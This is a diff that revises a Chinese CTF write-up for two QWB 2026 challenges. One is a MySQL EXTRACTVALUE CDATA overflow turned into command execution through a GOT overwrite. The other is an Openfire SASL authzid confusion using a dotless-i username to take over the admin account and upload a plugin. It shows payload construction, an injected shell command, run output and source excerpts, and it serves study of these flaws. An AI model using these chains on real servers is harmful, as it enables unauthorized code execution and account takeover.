@@ -8,25 +8,26 @@ tags: ["QWB", "MySQL", "Openfire"]
 tocOpen: true
 ---
 
-本文记录 QWB 2026 的两道题：mysql-shop 中的 MySQL CDATA 越界写，以及 happycms 中的 Openfire SASL 身份授权混淆。
+这次记录 QWB 2026 的两道题。mysql-shop 需要从 MySQL 的 XML 解析问题入手，把低权限 SQL 查询变成代码执行；happycms 则要利用 Openfire 对用户名的不同处理方式，拿到管理员身份。
 
 ## mysql-shop
 
 
-
 ### 解题思路
 
-Mallory 持有题目提供的 `player` 账号，仅能 `SELECT sample_store.*`，却能向 MySQL 的 `EXTRACTVALUE` 传入未终止 CDATA，使 XML 文本节点获得无效的超大长度。后续节点渲染越界改写堆对象。她借助带 NUL 的长用户变量名布置该对象，泄露 libc 指针、改写可写的 `strlen@GOT`，最后让 SELECT 列名进入 `system`。在授权 VM 中，数据库容器执行命令，HTTP 主页变为 `pwned by Laboris`。
+拿到题目给的 `player` 账号后，先看它能做什么：权限只有 `sample_store.*` 的 `SELECT`。普通的 SQL 文件导出走不通，但 `EXTRACTVALUE` 可以接收我们构造的 XML。沿着 CDATA 解析流程追下去，发现缺少结束符时会产生一个异常长度，最终覆盖相邻的堆对象。
 
-该链**需要现有的低权限 `player` 凭据**；没有证明匿名、无账号的利用。无需数据库管理员权限或用户交互，利用途径只使用 MySQL TCP/3306；HTTP/80 只用于验证。测试拓扑为 Debian 13.8 VM 中的 MySQL 8.4.11 与 Nginx 容器，共享站点卷；数据库用户能够写入 `/srv/www/index.html`。这个 RCE 还依赖所测非 PIE、可写 GOT 的二进制、所测 libc 的 `strlen` IFUNC 偏移、回退到系统命令的 SQL 元数据路径，以及允许反斜杠转义的 SQL mode。其他部署是否满足这些条件未知。
+我的思路是用带 NUL 的长用户变量名调整堆布局，再利用被覆盖的变量对象读出 libc 地址、改写 `strlen@GOT`，最后借 SELECT 列元数据触发 `system`。攻击使用 MySQL 3306 端口；HTTP 只用来检查共享站点的首页是否被改写。
 
-在可取得的发布标签中，8.4.0–8.4.11 均保留导致错误长度的分支；8.4.13 与 8.4.13.1 的源码有修复。公开仓库没有可核对的 8.4.12 标签，因此不把它列为已逐版检查的源码快照。核对提交历史可见，[2006 年的 Bug#18285 变更](https://github.com/mysql/mysql-server/commit/9bf1fb4c198f6a80dbee8d0ff3e2f279a415ba89)引入 CDATA 扫描及减去开头九字节、结尾三字节的处理，却没有在扫描不到结束符时拒绝该节点；[2026 年的 Bug#39905057 变更](https://github.com/mysql/mysql-server/commit/295b58e4d3be9cac3c9f8cf953255a7f89682e6e)增加了未终止 CDATA 的错误路径，且已包含在 8.4.13 标签中。8.4.0 是**最早核对到受影响源码的 8.4 发布版**，并非断言整个产品的首个受影响版本；未逐一核对 2006 年以来的发布版。
+这条链需要题目提供的低权限账号，还依赖目标的 SQL 转义规则、可写 GOT、libc 偏移和具体的列元数据路径；不是拿到任意 MySQL 都能直接复用。测试环境中 MySQL 8.4.11 与 Nginx 共享站点卷，数据库容器能够写入 `/srv/www/index.html`。
+
+顺手查了下版本：可取得的 8.4.0–8.4.11 标签均保留相关分支，8.4.13 和 8.4.13.1 的源码已经加入检查；公开仓库没有可核对的 8.4.12 标签。[2006 年的变更](https://github.com/mysql/mysql-server/commit/9bf1fb4c198f6a80dbee8d0ff3e2f279a415ba89)引入了这段 CDATA 扫描，[2026 年的变更](https://github.com/mysql/mysql-server/commit/295b58e4d3be9cac3c9f8cf953255a7f89682e6e)增加了未终止时的报错。8.4.0 只是我核对到的最早受影响的 **8.4** 标签，并不代表历史上第一个受影响版本。
 
 ### 原理分析
 
 #### 入口与 XML 错误长度
 
-我们从 `player` 发出的 `SELECT EXTRACTVALUE(...)` 开始。`Item_func_xml_extractvalue::val_str` 求出 XML 参数，调用解析器，再渲染 XPath 节点集。下列方法的失败分支会把解析错误变成 SQL NULL；本输入没有进入那个分支。
+先看入口。`player` 可以执行 `SELECT EXTRACTVALUE(...)`，`Item_func_xml_extractvalue::val_str` 会解析 XML 参数，再渲染 XPath 节点集。关键在于：如果解析器没有正确报告错误，后面的渲染逻辑就会继续使用异常节点。
 
 **MySQL 8.4.11, `sql/item_xmlfunc.cc:2481-2497`**
 
@@ -93,7 +94,7 @@ static bool parse_xml(String *raw_xml, ParsedXML *parsed_xml_buf) {
 }
 ```
 
-扫描器先把 `a.beg` 与 `a.end` 都设为 CDATA 起点。对于 PoC 中没有 `]]>` 的后缀，循环不更新 `a.end`，却仍把 token 标成 `MY_XML_CDATA`。
+问题出在 CDATA 的结束符。扫描开始时，`a.beg` 和 `a.end` 都指向起点；如果一直没有找到 `]]>`，`a.end` 不会更新，代码却仍然返回 `MY_XML_CDATA`。
 
 **MySQL 8.4.11, `strings/xml.cc:164-185`**
 
@@ -122,7 +123,7 @@ static bool parse_xml(String *raw_xml, ParsedXML *parsed_xml_buf) {
     lex = MY_XML_CDATA;
 ```
 
-解析器对这个 token 无条件令 `a.beg += 9`、`a.end -= 3`。因此实际差值为 `-12`；转为 64 位 `size_t` 后是 `2^64 - 12`。代码没有在回调前拒绝未终止的 CDATA。
+接下来解析器仍把开头的 9 字节和结尾的 3 字节扣掉。此时 `end - beg` 实际是 `-12`，转成 64 位 `size_t` 后变成 `2^64 - 12`，而未终止的 CDATA 在进入回调前并没有被拒绝。
 
 **MySQL 8.4.11, `strings/xml.cc:335-350`**
 
@@ -172,7 +173,7 @@ int xml_value(MY_XML_PARSER *st, const char *attr, size_t len) {
 }
 ```
 
-XPath 节点集渲染随后把该文本节点长度传给 `String::append`。目标使用的字符集走 ASCII 兼容分支；`m_length + arg_length` 发生回绕，而 `memcpy` 仍收到极大长度。隔离副本的调试记录在这一调用处测到 `18446744073709551604`，并观察到邻接堆对象被改写。
+接下来才真正发生越界。XPath 渲染把这个长度交给 `String::append`；在目标字符集走到的 ASCII 兼容分支中，`m_length + arg_length` 回绕，而 `memcpy` 收到的仍是超大长度。本地调试时，这里的参数为 `18446744073709551604`，也观察到了相邻堆对象被覆盖。
 
 **MySQL 8.4.11, `sql/item_xmlfunc.cc:162-184`**
 
@@ -232,7 +233,7 @@ bool String::append(const char *s, size_t arg_length) {
 
 #### 可控对象、地址泄露和写入
 
-PoC 用带 `\0` 的引号变量名布置持久对象。语法允许 `@` 后接文本 token；词法器在本环境的 SQL mode 下把 `\0` 解码为 NUL。`NO_BACKSLASH_ESCAPES` 不在目标的 `@@sql_mode` 中，这一条件由实际查询确认。
+有了越界写，还需要找一个合适的堆对象接住它。这里用的是带 `\0` 的引号用户变量名：语法允许 `@` 后接文本 token，目标的 `@@sql_mode` 又没有 `NO_BACKSLASH_ESCAPES`，因此词法器会把 `\0` 解码为 NUL。
 
 **MySQL 8.4.11, `sql/sql_yacc.yy:11456-11470`**
 
@@ -277,7 +278,7 @@ rvalue_system_or_user_variable:
                 break;
 ```
 
-变量名检查的循环以 NUL 作为结束条件，但对象分配使用 `name.length()`。因此前半部分通过长度检查，后半部分仍改变 `user_var_entry` 的分配大小；这是一项布局辅助条件，本身不是越界写。
+有意思的地方是，变量名检查遇到 NUL 就停止，但对象分配仍使用完整的 `name.length()`。这样前半段可以通过检查，后半段又能调整 `user_var_entry` 的分配大小。它负责布置堆，并不是越界写的根因。
 
 **MySQL 8.4.11, `sql/table.cc:3783-3812`**
 
@@ -335,7 +336,7 @@ user_var_entry *user_var_entry::create(THD *thd, const Name_string &name,
 }
 ```
 
-对象字段依次包含 `m_ptr`、`m_length`、`m_type` 和 `m_owner`。PoC 把 `m_ptr` 指向可写的 `strlen@GOT`、把长度设为 16，并令 `m_owner` 指向目标映像内一段可用的零初始化锁存储。`SELECT HEX(@victim)` 于是读出 GOT 中的 libc 指针；这一泄露已在 VM 上观察到。
+接着看 `user_var_entry`。PoC 把 `m_ptr` 改成可写的 `strlen@GOT`，把长度设为 16，再给 `m_owner` 指向目标映像中可用的零初始化锁存储。此时执行 `SELECT HEX(@victim)`，就能从 GOT 读出 libc 指针；这个泄露在 VM 中得到了验证。
 
 **MySQL 8.4.11, `sql/item_func.h:3110-3136`**
 
@@ -369,7 +370,7 @@ user_var_entry *user_var_entry::create(THD *thd, const Name_string &name,
   DTCollation collation;      // Collation with attributes
 ```
 
-写入阶段给该变量赋 15 字节字符串。`store` 传给 `mem_realloc` 的长度为 16，恰好等于伪造的 `m_length`，所以它不调用 `my_realloc`，而直接写入 `m_ptr`。前八字节是计算出的 `system` 地址，后七字节保留相邻 GOT 指针，末尾 NUL 覆盖其原本为零的高字节。
+写入时给变量赋一个 15 字节字符串。`store` 传给 `mem_realloc` 的长度是 16，恰好等于伪造的 `m_length`，于是跳过重新分配，直接写向 `m_ptr`。前 8 字节放 `system` 地址，后 7 字节保留相邻 GOT 指针，末尾 NUL 则覆盖其原本为零的高字节。
 
 **MySQL 8.4.11, `sql/item_func.cc:6096-6112`**
 
@@ -424,7 +425,7 @@ bool user_var_entry::store(const void *from, size_t length, Item_result type) {
 
 #### 命令触发与修复
 
-协议在发送 SELECT 列元数据时对列名调用 `strlen`。PoC 使用命令字符串作为 SELECT 字面量，目标构建把它作为 `field->col_name`；本地 GDB 跟踪确认了实参。GOT 槽已改为 `system` 后，这个调用执行 `printf 'pwned by Laboris' > /srv/www/index.html`，并由目标 HTTP 响应证实文件内容改变。
+最后还差一次调用。MySQL 发送 SELECT 列元数据时会对列名调用 `strlen`；目标构建会把 SELECT 字面量作为 `field->col_name`，本地 GDB 跟踪也确认了这个参数。把 GOT 槽改为 `system` 后，列名里的 `printf 'pwned by Laboris' > /srv/www/index.html` 就成了要执行的命令。
 
 **MySQL 8.4.11, `sql/protocol_classic.cc:3179-3189`**
 
@@ -481,21 +482,21 @@ MySQL 8.4.13 的源码增加了专门的未终止 CDATA token，并在执行减�
         continue;
 ```
 
-修复应保证结束分隔符实际存在、`end >= beg`，并在任何指针差转为无符号长度之前返回错误。回归测试应覆盖无结束符、正常 CDATA、较长前缀以及低权限 SELECT 路径。
+修复的关键是在计算长度前确认结束符存在，并保证 `end >= beg`。这里核对的是修复版本的源码，还没有在 8.4.13 上运行同一份 PoC。
 
 ### 利用与验证
 
 测试环境为 x86-64 Debian 13.8 VM 内的官方 MySQL 8.4.11 容器，数据库镜像内为 Oracle Linux 9 用户态；攻击端使用 Python 3.14.6 与 PyMySQL 1.4.6。`SHOW GRANTS` 实际返回 `USAGE ON *.*` 与 `SELECT ON sample_store.*`，`@@secure_file_priv` 为 `NULL`，`@@sql_mode` 不含 `NO_BACKSLASH_ESCAPES`。因此普通 SQL 文件导出并非本次写主页的路径。
 
-PoC 文件为 `poc/exploit_mysql_shop.py`，SHA-256：`d8edd4e9e95650753d316032d0f96afb0db691e46f95bf299215b59f7cf2ac0f`。将下方代码保存为 `poc/exploit_mysql_shop.py`，安装 PyMySQL 后，通过 `--password` 或 `MYSQL_SHOP_PASSWORD` 提供题目中的 `player` 密码并运行：
+将下面的脚本保存为 `poc/exploit_mysql_shop.py`，安装 PyMySQL，并通过 `--password` 或 `MYSQL_SHOP_PASSWORD` 提供题目中的 `player` 密码：
 
 ```bash
 python3 poc/exploit_mysql_shop.py --password "$MYSQL_SHOP_PASSWORD"
 ```
 
-这个发现针对 **MySQL 协议**，没有触发漏洞的 HTTP 请求。原始 MySQL 线包未保存。已运行脚本通过 PyMySQL 的 `cursor.execute` 发出 `SELECT EXTRACTVALUE(%s, '/')`、`SELECT HEX(@victim)`、`SELECT HEX(@victim:=%s)` 和 `SELECT %s` 等 COM\_QUERY 语句；这描述的是实际 PoC 源码的输入，**不是伪称抓取的原始线包**。下方完整源码逐字节确定变量名、XML 后缀和赋值载荷。XML 参数由 `b"P" * 352 + b"<![CDATA[" + forged_suffix()` 构成，CDATA 不含结束符；最后一个 SELECT 的参数为写入共享主页的 shell 命令。
+漏洞触发走的是 **MySQL 协议**，不是 HTTP。脚本依次执行 `EXTRACTVALUE`、读取与赋值用户变量，再发送最后的 SELECT；XML 参数是 `b"P" * 352 + b"<![CDATA[" + forged_suffix()`，刻意不带 CDATA 结束符。这里保留的是脚本与运行输出，没有原始 MySQL 线包。
 
-本地对照：闭合 CDATA 加长注释的八次预热查询均正常完成；未闭合 CDATA 的利用查询在本地同镜像副本产生 libc 泄露，GDB 硬件监视点记录 GOT 写入，命令创建的标记文件在副本内确实存在。目标 VM 首次未经预热的试验未命中布局；随后按 PoC 的八次合法预热完成完整链条。先前 HTTP 响应包含 `<h1>Sample store</h1>`，首次成功后独立 `curl` 得到 `pwned by Laboris`。交付的独立程序又在目标上运行一次，实际输出：
+本地对照时，闭合 CDATA 的八次预热查询正常完成；使用未闭合 CDATA 后，副本中出现 libc 泄露，GDB 硬件监视点也记录到了 GOT 写入。目标第一次直接尝试没有命中堆布局，加入八次预热后链条跑通。原首页包含 `<h1>Sample store</h1>`，成功后再用 `curl` 检查，返回 `pwned by Laboris`：
 
 ```txt
 attempt 1: heap grooming
@@ -503,7 +504,7 @@ libc=0x7fc03f45b000 system=0x7fc03f4aa520
 verified http://192.168.100.123/: pwned by Laboris
 ```
 
-`python3 -m py_compile` 已通过；上述目标输出是程序真实运行记录。报告没有 8.4.13 的运行结果。脚本会改写主页，失败布局也可能使 `mysqld` 重启；演示环境可通过题目快照恢复。用户要求保留成功后的主页，因此未做清理。
+脚本会修改共享主页；堆布局没有命中时也可能导致 `mysqld` 重启。以上是目标环境的运行结果，8.4.13 仅核对过源码，没有做运行验证。
 
 完整 Python PoC：
 
@@ -694,24 +695,23 @@ if __name__ == "__main__":
 ## happycms
 
 
-
 ### 解题思路
 
-Mallory 起初没有任何账户或凭据。她通过 XMPP 带内注册创建 `admın`（中间字符为 U+0131 无点 i），用自己设置的密码作为 SASL PLAIN 认证身份 `authcid`，同时请求 `admin` 作为授权身份 `authzid`。服务器在默认的忽略大小写策略中使用 Java `equalsIgnoreCase`；它把数据库中不同的两个用户名当成相同身份，绑定了 `admin@192.168.247.128/laboris`。随后 Mallory 通过该会话重置真实管理员的口令，登录 HTTP 管理后台并上传 Java 插件。实验中的插件改写了公开首页，独立未登录 GET 返回 `Hacked by Laboris`。这里跨越的是 `authcid` 与 `authzid` 的账户身份边界；没有会话窃取、TLS 破解、预先持有的账户或 SSH 登录。
+这题从 Openfire 的 XMPP 注册和 SASL 认证入手。先注册 `admın`：注意中间的 `ı` 是 U+0131 无点 i，并不是普通的 `i`。账户存储把它和 `admin` 当作两个不同用户，但默认授权策略使用 Java 的 `equalsIgnoreCase` 比较时，却会把两者判成相同。
 
-验证目标是获授权的 Ubuntu 24.04.3 x86\_64 实验 VM `192.168.247.128`，XMPP 5222，HTTP 管理端口 9090。链路要求带内注册、密码修改、`xmpp.auth.ignorecase` 和插件上传均启用，且已有 `admin` 账户。下列 5.1.2 JAR 的默认值支持这些设置；VM 的端到端运行证实当时的有效配置，其他部署的启用比例未知。运行记录只有一次完整成功结果，不能推断总体成功率。
+利用时，用 `admın` 和自己设置的密码完成认证，同时请求以 `admin` 身份授权。绑定成功后，通过 XMPP 会话修改真正管理员的密码，再登录管理后台上传插件。测试中插件改写了公开首页，未登录访问返回 `Hacked by Laboris`。
 
-我核对了从 VM 磁盘只读提取的 JAR、JADX 1.5.6 重建代码、PoC 和保留的运行记录。原始 HTTP 插件上传 POST 未保留，下面的验证记录会说明这一证据缺口。
+这条链依赖带内注册、密码修改、忽略大小写的默认授权策略和插件上传均可用，且目标中已有 `admin`。验证使用 Openfire 5.1.2：XMPP 端口为 5222，管理后台端口为 9090。只有一次完整成功记录，其他部署是否满足这些条件不能直接推断。
 
 ### 原理分析
 
-**预期边界。** 用户名在账户存储中不同，`admın` 的密码只能认证 `admın`，不能授权为 `admin`。Openfire 5.1.2 的受测主 JAR 来自 VM 磁盘 `../../extracted/openfire/lib/xmppserver-5.1.2.jar`，SHA-256 `7242ef85fc86f3bb762c63a5ee4a428634fbe81b47bfda3220891f8354c47e2e`。依赖 `../../extracted/openfire/lib/libidn-1.35.jar` 的 SHA-256 为 `9090d92c93fc270c592680090473aae73e59131db2b6291f62025fc2c158d32d`。以下 Java 片段是这两个 JAR 经 JADX 1.5.6 重建的代码；行号仅是重建输出的生成行号，并非原始源码行号。原始 `web.xml` 与 PoC 插件源码会分别标注。关键策略还由字节码检查确认：`DefaultAuthorizationPolicy` 调用 `String.equalsIgnoreCase`，`UserManager` 调用 `Stringprep.nodeprep`，`IQRegisterHandler` 使用上述默认值并调用 `User.setPassword`。
+下面的 Java 片段来自 VM 中 Openfire 5.1.2 和 libidn 1.35 的 JAR，经 JADX 1.5.6 重建；标注的行号属于反编译结果，不是原始源码行号。字节码检查也确认了关键调用。先沿着注册流程看：为什么 `admın` 能作为独立用户存在，随后又被当成 `admin`？
 
 #### 可匿名注册的不同账户
 
 注册处理器在未显式覆盖时把带内注册及密码修改设为 true。可读写的用户 provider 也是本次实验所需条件。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/handler/IQRegisterHandler.java`, generated lines 93–96 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/handler/IQRegisterHandler.java` (JADX 重建, 93–96):**
 
 ```java
         JiveGlobals.migrateProperty("register.inband");
@@ -722,7 +722,7 @@ Mallory 起初没有任何账户或凭据。她通过 XMPP 带内注册创建 `a
 
 XMPP `jabber:iq:register` 的 `set` IQ 被送入以下 handler；没有会话时返回错误，但未认证的已连接会话仍可进入 `set` 分支。下列两个片段来自同一大函数，中间省略 `get` 查询分支。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/handler/IQRegisterHandler.java`, generated lines 100–111 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/handler/IQRegisterHandler.java` (JADX 重建, 100–111):**
 
 ```java
     public IQ handleIQ(IQ packet) throws PacketException, UnauthorizedException {
@@ -739,7 +739,7 @@ XMPP `jabber:iq:register` 的 `set` IQ 被送入以下 handler；没有会话时
         }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/handler/IQRegisterHandler.java`, generated lines 149–298 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/handler/IQRegisterHandler.java` (JADX 重建, 149–298):**
 
 ```java
         } else if (IQ.Type.set.equals(packet.getType())) {
@@ -894,11 +894,11 @@ XMPP `jabber:iq:register` 的 `set` IQ 被送入以下 handler；没有会话时
         return null;
 ```
 
-首次请求的 `<username>` 为 `admın`、`<password>` 为随机自设密码；`session.isAuthenticated()` 为 false，`registrationEnabled` 为 true，密码非空，执行 `createUser(username, password, name, email)` 并返回成功 IQ。第二次请求在已绑定的会话中提交 `<username>admin</username>` 与新口令；此时 `session.isAuthenticated()` 为 true，`onlyPassword` 为 true，`canChangePassword` 为 true，`getUser(session.getUsername())` 取得真实 `admin`。`user2.getUsername().equalsIgnoreCase(username)` 为 true，故执行 `user2.setPassword(password)`；这里没有要求输入旧管理员密码。若禁用密码修改，前面的 forbidden 分支会阻止该步。
+第一次请求在未认证的已连接会话中注册 `admın`，密码由我们自己设置；带内注册开启时，处理器调用 `createUser` 并返回成功。等后面拿到 `admin` 绑定会话，再次发送仅修改密码的请求，就会走 `user2.setPassword(password)`，不要求输入原管理员密码。这个后续步骤还要求密码修改功能开启。
 
 `createUser` 的最终账户键先经过 libidn `nodeprep`，随后交给 provider。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/user/UserManager.java`, generated lines 102–128 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/user/UserManager.java` (JADX 重建, 102–128):**
 
 ```java
     public User createUser(String username, String password, String name, String email) throws UserAlreadyExistsException {
@@ -930,7 +930,7 @@ XMPP `jabber:iq:register` 的 `set` IQ 被送入以下 handler；没有会话时
     }
 ```
 
-**`../../extracted/openfire/lib/libidn-1.35.jar` → `gnu/inet/encoding/Stringprep.java`, generated lines 53–85 (JADX 1.5.6, bounded exact excerpt).**
+**`gnu/inet/encoding/Stringprep.java` (JADX 重建, 53–85):**
 
 ```java
     public static String nodeprep(String str) throws StringprepException, NullPointerException {
@@ -974,7 +974,7 @@ XMPP `jabber:iq:register` 的 `set` IQ 被送入以下 handler；没有会话时
 
 PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；首字段是所请求的 `authzid`，第二字段是实际验密的 `authcid`。以下函数把两者分别传入密码回调和授权回调。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/sasl/SaslServerPlainImpl.java`, generated lines 36–83 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/sasl/SaslServerPlainImpl.java` (JADX 重建, 36–83):**
 
 ```java
     public byte[] evaluateResponse(byte[] response) throws SaslException {
@@ -1027,7 +1027,7 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
     }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/net/XMPPCallbackHandler.java`, generated lines 25–77 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/net/XMPPCallbackHandler.java` (JADX 重建, 25–77):**
 
 ```java
     public void handle(Callback[] callbacks) throws UnsupportedCallbackException, IOException {
@@ -1085,9 +1085,9 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
     }
 ```
 
-`VerifyPasswordCallback` 使用 `name=admın` 与 Mallory 自设密码调用 `AuthFactory.authenticate`，所以验密成功并未验证管理员口令。接着 `AuthorizeCallback` 保留不同的 `authcid=admın`、`authzid=admin`；它们不满足精确相等的映射分支，而调用 `AuthorizationManager.authorize(admin, admın)`。成功时 callback 的授权 ID 是 `admin`，PLAIN 返回成功。
+`VerifyPasswordCallback` 用 `admın` 和注册时的密码调用 `AuthFactory.authenticate`：这里验证的从来不是管理员密码。之后授权回调分别保留 `authcid=admın` 和 `authzid=admin`，进入 `AuthorizationManager.authorize(admin, admın)`；若授权成功，返回的身份就是 `admin`。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/auth/DefaultAuthorizationPolicy.java`, generated lines 13–79 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/auth/DefaultAuthorizationPolicy.java` (JADX 重建, 13–79):**
 
 ```java
     public static final SystemProperty<Boolean> IGNORE_CASE = SystemProperty.Builder.ofType(Boolean.class).setKey("xmpp.auth.ignorecase").setDefaultValue(true).setDynamic(true).build();
@@ -1159,7 +1159,7 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
     }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/auth/AuthorizationManager.java`, generated lines 76–100 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/auth/AuthorizationManager.java` (JADX 重建, 76–100):**
 
 ```java
     public static boolean authorize(String authzid, String authcid) {
@@ -1193,7 +1193,7 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
 
 下面的会话代码说明认证 token 如何设定会话 JID，以及后续 `getUsername()` 为什么返回地址节点。运行记录中的绑定结果 `admin@192.168.247.128/laboris` 同时验证了这条路径的实际效果。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/session/LocalClientSession.java`, generated lines 342–367 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/session/LocalClientSession.java` (JADX 重建, 342–367):**
 
 ```java
     public String getUsername() throws UserNotFoundException {
@@ -1228,7 +1228,7 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
 
 打包的 `web.xml` 将 `AuthCheck` 过滤器覆盖到 `*.jsp`。
 
-**`../../extracted/openfire/plugins/admin/webapp/WEB-INF/web.xml`, lines 68–71 (packaged original text).**
+**`openfire/plugins/admin/webapp/WEB-INF/web.xml` (打包文件, 68–71):**
 
 ```xml
     <filter-mapping>
@@ -1237,7 +1237,7 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
     </filter-mapping>
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/admin/AuthCheckFilter.java`, generated lines 142–177 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/admin/AuthCheckFilter.java` (JADX 重建, 142–177):**
 
 ```java
     public void doFilter(ServletRequest req, ServletResponse res, FilterChain chain) throws ServletException, IOException {
@@ -1278,9 +1278,9 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
     }
 ```
 
-因此未登录 `/plugin-admin.jsp` 会在过滤器中被重定向；下文的独立原始请求证实了 302 响应。真实 `admin` 口令被改变后，脚本的 HTTP 登录提交 `username=admin`、新密码与匹配的 CSRF cookie/字段。登录页核对管理员资格、调用 `AuthFactory.authenticate` 并把 token 放入会话。此处仅展示生成 JSP 的关键连续段；其 HTML 模板和其他认证机制不在此段。
+所以未登录访问 `/plugin-admin.jsp` 会被重定向，下方保留的请求也返回了 302。修改管理员密码后，脚本用新密码和匹配的 CSRF cookie/字段登录；登录代码核对管理员身份，调用 `AuthFactory.authenticate`，再把 token 放进会话。下方只截取了对应的连续代码。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/admin/login_jsp.java`, generated lines 220–266 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/admin/login_jsp.java` (JADX 重建, 220–266):**
 
 ```java
                 String username = ParamUtils.getParameter(request, "username");
@@ -1334,7 +1334,7 @@ PLAIN 载荷在脚本中是 UTF-8 `admin\0admın\0<注册密码>` 的 Base64；�
 
 插件上传 servlet 具有 `/plugin-admin.jsp` 路由和默认启用的上传开关。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/admin/servlet/PluginServlet.java`, generated lines 27–33 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/admin/servlet/PluginServlet.java` (JADX 重建, 27–33):**
 
 ```java
 @WebServlet({"/plugin-admin.jsp"})
@@ -1346,7 +1346,7 @@ public class PluginServlet extends HttpServlet {
     public static final SystemProperty<List<String>> EXPECTED_CONTENTTYPE = SystemProperty.Builder.ofType(List.class).setKey("plugins.upload.content-type-check.expected-value").setDefaultValue(List.of("application/x-java-archive", "application/java-archive")).setDynamic(true).buildList(String.class);
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/admin/servlet/PluginServlet.java`, generated lines 57–142 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/admin/servlet/PluginServlet.java` (JADX 重建, 57–142):**
 
 ```java
     protected void doPost(HttpServletRequest request, HttpServletResponse response) throws ServletException, IOException {
@@ -1439,7 +1439,7 @@ public class PluginServlet extends HttpServlet {
 
 脚本传 `uploadplugin`、与 cookie 相同的 `csrf` 和名为 `uploadfile` 的插件 JAR。过滤器先要求管理员会话；servlet 的 CSRF 检查通过、`uploadEnabled && uploadPlugin` 为 true，然后读取上传文件并调用 `installPlugin`。脚本只以最终 URL 中的 `uploadsuccess=true` 判断该 POST 的接受状态；原始 POST 报文和原始重定向响应没有留存。
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/container/PluginManager.java`, generated lines 127–191 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/container/PluginManager.java` (JADX 重建, 127–191):**
 
 ```java
     public boolean installPlugin(InputStream in, String pluginFilename) {
@@ -1509,7 +1509,7 @@ public class PluginServlet extends HttpServlet {
     }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/container/PluginManager.java`, generated lines 363–399 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/container/PluginManager.java` (JADX 重建, 363–399):**
 
 ```java
             Document pluginXML = SAXReaderUtil.readDocument(pluginConfig.toFile());
@@ -1551,7 +1551,7 @@ public class PluginServlet extends HttpServlet {
                 Thread.currentThread().setContextClassLoader(oldLoader);
 ```
 
-`installPlugin` 检查 JAR 魔数和 `plugin.xml`、写入插件目录并触发 monitor；加载片段从 `plugin.xml` 读取类名、实例化 Java 插件并调用 `initializePlugin`。此加载片段截取自更大的 `loadPlugin` 函数，省略了先前的版本与依赖检查以及后续初始化处理；这些守卫的实际通过由插件效果验证。已交付插件源码是：
+`installPlugin` 检查 JAR 和 `plugin.xml`，写入插件目录并触发加载；加载器再根据 `plugin.xml` 实例化插件，调用 `initializePlugin`。下面省略了更大函数中的版本、依赖检查等代码，本次插件产生的效果说明这些检查在实验中得以通过。插件代码如下：
 
 **`poc/LaborisPlugin.java`, lines 1–29 (delivered payload source).**
 
@@ -1589,9 +1589,9 @@ public final class LaborisPlugin implements Plugin {
 
 插件的 `initializePlugin` 把管理 Web 应用公开首页写为所示 HTML。独立未认证 HTTP GET 返回相同正文，证明这次实验中插件代码已执行并影响公开页面；不据此推断 Openfire 进程拥有 root 权限。
 
